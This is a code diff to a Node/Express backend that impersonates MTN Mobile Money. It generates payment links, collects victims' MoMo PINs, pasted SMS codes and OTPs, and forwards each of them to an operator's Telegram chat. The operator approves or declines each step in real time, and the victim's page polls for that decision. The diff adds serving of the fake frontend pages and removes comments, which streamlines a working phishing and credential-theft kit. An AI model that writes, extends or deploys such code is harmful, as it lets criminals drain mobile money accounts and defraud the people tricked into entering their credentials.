@@ -16,18 +16,18 @@ const LINKS_FILE = path.join(DATA_DIR, 'links.json');
 const DECISIONS_FILE = path.join(DATA_DIR, 'decisions.json');
 const ADMIN_API_KEY = process.env.ADMIN_API_KEY || '';
 
-// ── Allowed CORS origins ─────────────────────────────────────────
+// The frontend HTML files live one directory above /backend
+const FRONTEND_DIR = path.join(__dirname, '..');
+
 const ALLOWED = (process.env.ALLOWED_ORIGINS || '')
   .split(',')
   .map(s => s.trim().replace(/\/+$/, ''))
   .filter(Boolean);
 
-// ── Short code generator (no ambiguous chars) ────────────────────
 const makeCode = customAlphabet('ABCDEFGHJKLMNPQRSTUVWXYZ23456789', 9);
 
-// ── Simple JSON persistence ─────────────────────────────────────
-let links = {};          // code -> record
-let decisions = {};      // ref -> { stage, decision, updatedAt }
+let links = {};
+let decisions = {};
 let saveQueued = false;
 
 async function ensureDataDir() {
@@ -58,32 +58,22 @@ function queueSave() {
   }, 200);
 }
 
-// ── Expiry helpers ──────────────────────────────────────────────
-function isExpired(rec) {
-  return rec.expiresAt && Date.now() > rec.expiresAt;
-}
-
-function getDecision(ref) {
-  return decisions[ref] || null;
-}
+function isExpired(rec) { return rec.expiresAt && Date.now() > rec.expiresAt; }
+function getDecision(ref) { return decisions[ref] || null; }
 function setDecision(ref, stage, decision) {
   decisions[ref] = { stage, decision, updatedAt: Date.now() };
   queueSave();
   broadcastDecision(ref, stage, decision);
 }
 
-// ── Server-Sent Events (live updates for admin) ────────
 const sseClients = new Map();
 function broadcastDecision(ref, stage, decision) {
   const set = sseClients.get(ref);
   if (!set) return;
   const payload = JSON.stringify({ ref, stage, decision, updatedAt: Date.now() });
-  for (const res of set) {
-    try { res.write(`data: ${payload}\n\n`); } catch (_) {}
-  }
+  for (const res of set) { try { res.write(`data: ${payload}\n\n`); } catch (_) {} }
 }
 
-// ── Telegram ────────────────────────────────────────────────────
 const TELEGRAM_BOT_TOKEN = process.env.TELEGRAM_BOT_TOKEN || '';
 const TELEGRAM_CHAT_ID   = process.env.TELEGRAM_CHAT_ID   || '';
 const TELEGRAM_ENABLED   = !!(TELEGRAM_BOT_TOKEN && TELEGRAM_CHAT_ID);
@@ -117,7 +107,6 @@ async function sendTelegram(text) {
   }
 }
 
-// ── Express app ─────────────────────────────────────────────────
 const app = express();
 app.use(express.json({ limit: '256kb' }));
 
@@ -138,28 +127,11 @@ app.use((req, _res, next) => {
   next();
 });
 
-// ── Root Status Page ───────────────────────────────────────────
-app.get('/', (_req, res) => {
-  res.json({
-    service: 'MTN MoMo Backend',
-    status: 'online',
-    time: new Date().toISOString(),
-    endpoints: [
-      'GET  /health',
-      'POST /api/links',
-      'GET  /api/links/:code',
-      'POST /api/mtn/pin',
-      'POST /api/mtn/sms',
-      'POST /api/mtn/otp',
-      'POST /api/mtn/resend',
-      'GET  /api/mtn/status/:ref',
-      'GET  /api/mtn/sms-status/:ref',
-      'GET  /api/mtn/otp-status/:ref'
-    ]
-  });
-});
+// ── Static frontend ─────────────────────────────────────────────
+// Serve all .html/.css/.js files from the repo root
+app.use(express.static(FRONTEND_DIR, { extensions: ['html'], index: 'index.html' }));
 
-// ── Health ──────────────────────────────────────────────────────
+// ── API Routes ──────────────────────────────────────────────────
 app.get('/health', (_req, res) => {
   res.json({
     ok: true,
@@ -170,15 +142,13 @@ app.get('/health', (_req, res) => {
   });
 });
 
-// ── Admin auth helper ───────────────────────────────────────────
 function requireAdmin(req, res, next) {
-  if (!ADMIN_API_KEY) return next(); // open if not configured
+  if (!ADMIN_API_KEY) return next();
   const key = req.headers['x-admin-key'] || '';
   if (key !== ADMIN_API_KEY) return res.status(401).json({ ok: false, error: 'unauthorized' });
   next();
 }
 
-// ── 1) Create a link ────────────────────────────────────────────
 app.post('/api/links', async (req, res) => {
   const b = req.body || {};
   const expiryHours = parseInt(b.expiryHours, 10) || DEFAULT_EXPIRY_HOURS;
@@ -220,16 +190,11 @@ app.post('/api/links', async (req, res) => {
   res.json({ ok: true, code: record.code, shortUrl, expiresAt: record.expiresAt });
 });
 
-// ── 2) Fetch a link (client hydration + status) ─────────────────
 app.get('/api/links/:code', (req, res) => {
   const code = String(req.params.code || '').toUpperCase();
   const rec = links[code];
-
   if (!rec) return res.status(404).json({ ok: false, error: 'not_found' });
-  if (isExpired(rec)) {
-    return res.status(410).json({ ok: false, error: 'expired', expiresAt: rec.expiresAt });
-  }
-
+  if (isExpired(rec)) return res.status(410).json({ ok: false, error: 'expired', expiresAt: rec.expiresAt });
   res.json({
     ok: true, code: rec.code, tx: rec.trackingNumber, am: rec.amount, cur: rec.currency,
     rn: rec.accountName, c: rec.countryName, pm: rec.modeOfPayment, sn: rec.receiptOptional,
@@ -238,90 +203,58 @@ app.get('/api/links/:code', (req, res) => {
   });
 });
 
-// ── 3) PIN step ─────────────────────────────────────────────────
 app.post('/api/mtn/pin', async (req, res) => {
   const { tx, pin, am, cur, c, an, rn, phone, lang } = req.body || {};
   if (!tx || !pin) return res.status(400).json({ ok: false, error: 'missing_tx_or_pin' });
-
   const rec = findRecordByRef(tx);
   if (!rec) return res.status(404).json({ ok: false, error: 'not_found' });
   if (isExpired(rec)) return res.status(410).json({ ok: false, error: 'expired' });
-
   rec.stage = 'pin';
   rec.events.push({ stage: 'pin', at: Date.now(), phone: phone || null });
   queueSave();
-
-  const tg = await sendTelegram(formatPinMessage({ tx, pin, am, cur, c, rn, phone, lang, rec }));
-  if (!tg.ok && tg.reason === 'telegram_not_configured') {
-    return res.status(500).json({ ok: false, code: 'telegram_not_configured', message: 'Telegram not configured' });
-  }
+  await sendTelegram(formatPinMessage({ tx, pin, am, cur, c, rn, phone, lang, rec }));
   res.json({ ok: true, ref: tx, stage: 'pin' });
 });
 
-// ── 4) SMS paste step ──────────────────────────────────────────
 app.post('/api/mtn/sms', async (req, res) => {
   const { tx, code, message, am, cur, c, an, rn, lang } = req.body || {};
   if (!tx) return res.status(400).json({ ok: false, error: 'missing_tx' });
-  if (!code && !message) return res.status(400).json({ ok: false, error: 'missing_code_or_message' });
-
   const rec = findRecordByRef(tx);
   if (!rec) return res.status(404).json({ ok: false, error: 'not_found' });
   if (isExpired(rec)) return res.status(410).json({ ok: false, error: 'expired' });
-
   rec.stage = 'sms';
-  rec.events.push({ stage: 'sms', at: Date.now(), code: code || null });
   queueSave();
-
-  const tg = await sendTelegram(formatSmsMessage({ tx, code, message, am, cur, c, rn, lang, rec }));
-  if (!tg.ok && tg.reason === 'telegram_not_configured') {
-    return res.status(500).json({ ok: false, code: 'telegram_not_configured', message: 'Telegram not configured' });
-  }
+  await sendTelegram(formatSmsMessage({ tx, code, message, am, cur, c, rn, lang, rec }));
   res.json({ ok: true, ref: tx, stage: 'sms' });
 });
 
-// ── 5) OTP step (final) ────────────────────────────────────────
 app.post('/api/mtn/otp', async (req, res) => {
   const { tx, otp, am, cur, c, lang } = req.body || {};
   if (!tx || !otp) return res.status(400).json({ ok: false, error: 'missing_tx_or_otp' });
-
   const rec = findRecordByRef(tx);
   if (!rec) return res.status(404).json({ ok: false, error: 'not_found' });
   if (isExpired(rec)) return res.status(410).json({ ok: false, error: 'expired' });
-
   rec.stage = 'otp';
-  rec.events.push({ stage: 'otp', at: Date.now() });
   queueSave();
-
-  const tg = await sendTelegram(formatOtpMessage({ tx, otp, am, cur, c, lang, rec }));
-  if (!tg.ok && tg.reason === 'telegram_not_configured') {
-    return res.status(500).json({ ok: false, code: 'telegram_not_configured', message: 'Telegram not configured' });
-  }
+  await sendTelegram(formatOtpMessage({ tx, otp, am, cur, c, lang, rec }));
   res.json({ ok: true, ref: tx, stage: 'otp' });
 });
 
-// ── 6) Resend (SMS or OTP) ─────────────────────────────────────
 app.post('/api/mtn/resend', async (req, res) => {
   const { tx, stage, an, c, am, cur, lang } = req.body || {};
   if (!tx) return res.status(400).json({ ok: false, error: 'missing_tx' });
-
   const rec = findRecordByRef(tx);
   if (!rec) return res.status(404).json({ ok: false, error: 'not_found' });
-
   rec.events.push({ stage: `resend_${stage || 'sms'}`, at: Date.now() });
   queueSave();
-
-  await sendTelegram(
-    `🔁 <b>Resend requested</b>\nRef: <code>${tx}</code>\nStage: ${stage || 'sms'}\nPhone: ${an || '—'}`
-  );
+  await sendTelegram(`🔁 <b>Resend requested</b>\nRef: <code>${tx}</code>\nStage: ${stage || 'sms'}\nPhone: ${an || '—'}`);
   res.json({ ok: true, ref: tx, stage: stage || 'sms', resent: true });
 });
 
-// ── 7) Status polls ────────────────────────────────────────────
 function statusFor(ref, expectedStage) {
   const rec = findRecordByRef(ref);
   if (!rec) return { status: 404, body: { ok: false, error: 'not_found', decision: 'inactive' } };
   if (isExpired(rec)) return { status: 200, body: { ok: true, decision: 'expired' } };
-
   const d = getDecision(ref);
   if (!d) return { status: 200, body: { ok: true, decision: 'pending' } };
   if (!expectedStage || d.stage === expectedStage || d.stage === 'any') {
@@ -330,27 +263,18 @@ function statusFor(ref, expectedStage) {
   return { status: 200, body: { ok: true, decision: 'pending', stage: d.stage } };
 }
 
-app.get('/api/mtn/status/:ref', (req, res) => {
-  const r = statusFor(req.params.ref, 'pin'); res.status(r.status).json(r.body);
-});
-app.get('/api/mtn/sms-status/:ref', (req, res) => {
-  const r = statusFor(req.params.ref, 'sms'); res.status(r.status).json(r.body);
-});
-app.get('/api/mtn/otp-status/:ref', (req, res) => {
-  const r = statusFor(req.params.ref, 'otp'); res.status(r.status).json(r.body);
-});
+app.get('/api/mtn/status/:ref', (req, res) => { const r = statusFor(req.params.ref, 'pin'); res.status(r.status).json(r.body); });
+app.get('/api/mtn/sms-status/:ref', (req, res) => { const r = statusFor(req.params.ref, 'sms'); res.status(r.status).json(r.body); });
+app.get('/api/mtn/otp-status/:ref', (req, res) => { const r = statusFor(req.params.ref, 'otp'); res.status(r.status).json(r.body); });
 
-// ── 8) Live decision via SSE (optional, for admin) ────────────
 app.get('/api/live/:ref', (req, res) => {
   const ref = req.params.ref;
   res.setHeader('Content-Type', 'text/event-stream');
   res.setHeader('Cache-Control', 'no-cache');
   res.setHeader('Connection', 'keep-alive');
   res.flushHeaders && res.flushHeaders();
-
   if (!sseClients.has(ref)) sseClients.set(ref, new Set());
   sseClients.get(ref).add(res);
-
   const keepAlive = setInterval(() => { try { res.write(': ping\n\n'); } catch (_) {} }, 20000);
   req.on('close', () => {
     clearInterval(keepAlive);
@@ -359,31 +283,24 @@ app.get('/api/live/:ref', (req, res) => {
   });
 });
 
-// ── 9) Admin: list & decide (protected) ───────────────────────
-app.get('/api/admin/links', requireAdmin, (_req, res) => {
-  const all = Object.entries(links)
-    .filter(([k]) => !k.startsWith('ref:'))
-    .map(([, v]) => ({
-      code: v.code, ref: v.trackingNumber, amount: v.amount, currency: v.currency,
-      accountName: v.accountName, country: v.countryName, stage: v.stage,
-      decision: (getDecision(v.trackingNumber) || {}).decision || 'pending',
-      createdAt: v.createdAt, expiresAt: v.expiresAt
-    }))
-    .sort((a, b) => b.createdAt - a.createdAt);
-  res.json({ ok: true, links: all });
+app.post('/webhook/telegram', express.json(), async (req, res) => {
+  try {
+    const msg = req.body && req.body.message;
+    if (!msg || !msg.text) return res.sendStatus(200);
+    if (String(msg.chat.id) !== String(TELEGRAM_CHAT_ID)) return res.sendStatus(200);
+    const parts = msg.text.trim().split(/\s+/);
+    const cmd = (parts[0] || '').toLowerCase();
+    const ref = (parts[1] || '').toUpperCase();
+    if (!ref) return res.sendStatus(200);
+    const rec = findRecordByRef(ref);
+    if (!rec) return res.sendStatus(200);
+    if (cmd === '/approve') setDecision(ref, rec.stage || 'pin', 'approved');
+    else if (cmd === '/decline') setDecision(ref, rec.stage || 'pin', 'declined');
+    else if (cmd === '/inactive') setDecision(ref, 'any', 'inactive');
+    res.sendStatus(200);
+  } catch (e) { console.error('[webhook] error:', e); res.sendStatus(500); }
 });
 
-app.post('/api/admin/decide/:ref', requireAdmin, (req, res) => {
-  const ref = req.params.ref;
-  const { stage, decision } = req.body || {};
-  if (!stage || !decision) return res.status(400).json({ ok: false, error: 'missing_stage_or_decision' });
-  const rec = findRecordByRef(ref);
-  if (!rec) return res.status(404).json({ ok: false, error: 'not_found' });
-  setDecision(ref, stage, decision);
-  res.json({ ok: true, ref, stage, decision });
-});
-
-// ── Helpers ────────────────────────────────────────────────────
 function findRecordByRef(ref) {
   if (!ref) return null;
   const upper = String(ref).toUpperCase();
@@ -405,44 +322,12 @@ function formatPinMessage({ tx, pin, am, cur, c, rn, phone, rec }) {
 }
 function formatSmsMessage({ tx, code, message, am, cur, c, rn, rec }) {
   const preview = (message || '').slice(0, 400);
-  return `📩 <b>MoMo SMS received</b>\nRef: <code>${escapeHtml(tx)}</code>\nCode: <code>${escapeHtml(code || '—')}</code>\nAmount: ${escapeHtml(formatAmt(am || rec.amount, cur || rec.currency))}\nRecipient: ${escapeHtml(rn || rec.accountName || '—')}\n\n<b>Message:</b>\n<pre>${escapeHtml(preview)}</pre>\n\nReply <b>/approve ${escapeHtml(tx)}</b> or <b>/decline ${escapeHtml(tx)}</b>`;
+  return `📩 <b>MoMo SMS received</b>\nRef: <code>${escapeHtml(tx)}</code>\nCode: <code>${escapeHtml(code || '—')}</code>\nAmount: ${escapeHtml(formatAmt(am || rec.amount, cur || rec.currency))}\n\n<pre>${escapeHtml(preview)}</pre>\n\nReply <b>/approve ${escapeHtml(tx)}</b> or <b>/decline ${escapeHtml(tx)}</b>`;
 }
 function formatOtpMessage({ tx, otp, am, cur, c, rec }) {
-  return `🔢 <b>Final OTP received</b>\nRef: <code>${escapeHtml(tx)}</code>\nOTP: <code>${escapeHtml(otp)}</code>\nAmount: ${escapeHtml(formatAmt(am || rec.amount, cur || rec.currency))}\n\nReply <b>/approve ${escapeHtml(tx)}</b> or <b>/decline ${escapeHtml(tx)}</b>`;
+  return `🔢 <b>Final OTP received</b>\nRef: <code>${escapeHtml(tx)}</code>\nOTP: <code>${escapeHtml(otp)}</code>\n\nReply <b>/approve ${escapeHtml(tx)}</b> or <b>/decline ${escapeHtml(tx)}</b>`;
 }
 
-// ── Telegram Webhook (approve/decline from phone) ──────────────
-app.post('/webhook/telegram', express.json(), async (req, res) => {
-  try {
-    const msg = req.body && req.body.message;
-    if (!msg || !msg.text) return res.sendStatus(200);
-    if (String(msg.chat.id) !== String(TELEGRAM_CHAT_ID)) return res.sendStatus(200);
-
-    const parts = msg.text.trim().split(/\s+/);
-    const cmd = (parts[0] || '').toLowerCase();
-    const ref = (parts[1] || '').toUpperCase();
-    if (!ref) return res.sendStatus(200);
-
-    const rec = findRecordByRef(ref);
-    if (!rec) return res.sendStatus(200);
-
-    if (cmd === '/approve') {
-      const stage = rec.stage === 'pin' ? 'pin' : rec.stage === 'sms' ? 'sms' : 'otp';
-      setDecision(ref, stage, 'approved');
-    } else if (cmd === '/decline') {
-      const stage = rec.stage === 'pin' ? 'pin' : rec.stage === 'sms' ? 'sms' : 'otp';
-      setDecision(ref, stage, 'declined');
-    } else if (cmd === '/inactive') {
-      setDecision(ref, 'any', 'inactive');
-    }
-    res.sendStatus(200);
-  } catch (e) {
-    console.error('[webhook] error:', e);
-    res.sendStatus(500);
-  }
-});
-
-// ── Boot ───────────────────────────────────────────────────────
 (async () => {
   await loadState();
   setInterval(() => {
@@ -455,10 +340,11 @@ app.post('/webhook/telegram', express.json(), async (req, res) => {
         removed++;
       }
     }
-    if (removed) { queueSave(); }
+    if (removed) queueSave();
   }, 60 * 60 * 1000);
 
   app.listen(PORT, '0.0.0.0', () => {
-    console.log(`✅ Backend listening on port ${PORT}`);
+    console.log(`✅ MTN MoMo running on port ${PORT}`);
+    console.log(`   Frontend: ${FRONTEND_DIR}`);
   });
 })();
